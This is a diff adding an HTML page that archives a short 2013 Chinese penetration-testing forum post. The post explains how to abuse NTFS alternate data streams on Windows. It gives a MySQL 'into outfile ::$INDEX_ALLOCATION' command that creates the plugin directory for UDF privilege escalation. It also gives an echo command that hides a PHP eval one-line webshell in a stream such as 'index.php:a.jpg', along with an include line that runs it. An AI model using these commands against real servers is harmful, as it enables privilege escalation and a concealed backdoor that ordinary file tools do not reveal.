@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Win下MySQL提权时无法创建目录解决办法及数据流隐藏Webshell</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Win下MySQL提权时无法创建目录解决办法及数据流隐藏Webshell</h1>
+
+<div class="meta">
+
+作者：Mapconf
+
+<br>
+
+发布时间：2013-07-12 17:00:47
+
+<br>
+
+浏览：3783
+
+&nbsp;&nbsp;
+
+评论：9
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Win下MySQL提权时无法创建目录解决办法及数据流隐藏Webshell</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2013-07-12 17:00:47</span>
+<span class="meta_comments"><a href="articles-23491.html#comments">9</a></span>
+                        <span class="meta_author"><a href="members-profile-6327.html" title="Mapconf" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Mapconf</a></span>
+                        <span class="meta_eyes">3783</span>
+                        <span class="meta_thumbs_up">4</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">这个其实是NTFS惹的祸。NTFS中的ADS（交换数据流）可以建立目录，隐藏webshell等等。<br>
+<br>
+<strong>0x01 Mysql创建目录</strong><br>
+<br>
+当MySQL版本较高时，自定义函数的dll需要放在mysql目录下的lib\plugin\。一般普通的脚本是没有在这个文件夹下创建文件夹的权限的。这里可以用到ads来突破：<div id="code0"><pre><code>select 'xxx' into outfile 'D:\\mysql\\lib::$INDEX_ALLOCATION';</code></pre></div>会在mysql目录下生成一个lib目录，这样你就可以将你的udf放在这个插件目录下了。&nbsp; &nbsp;<br>
+<br>
+<strong>0x02 隐藏webshell</strong><br>
+<br>
+在服务器上echo一个数据流文件进去，比如index.php是网页正常文件，我们可以这样子搞：<div id="code1"><pre><code>echo ^&lt;?php @eval(request[xxx])?^&gt;&nbsp;&nbsp;&gt; index.php:a.jpg</code></pre></div>这样子就生成了一个不可见的shell a.jpg，常规的文件管理器、type命令，dir命令、del命令发现都找不出那个a.jpg的。我们可以在另外一个正常文件里把这个ADS文件include进去，&lt;?php include(‘index.php:a.jpg’)?&gt;，这样子就可以正常解析我们的一句话了。<br>
+其他ads的利用各位可以参考互联网。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/63/27_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6327.html"><span>Mapconf</span></a><span class="posts">15篇文章</span><span class="posts">608篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
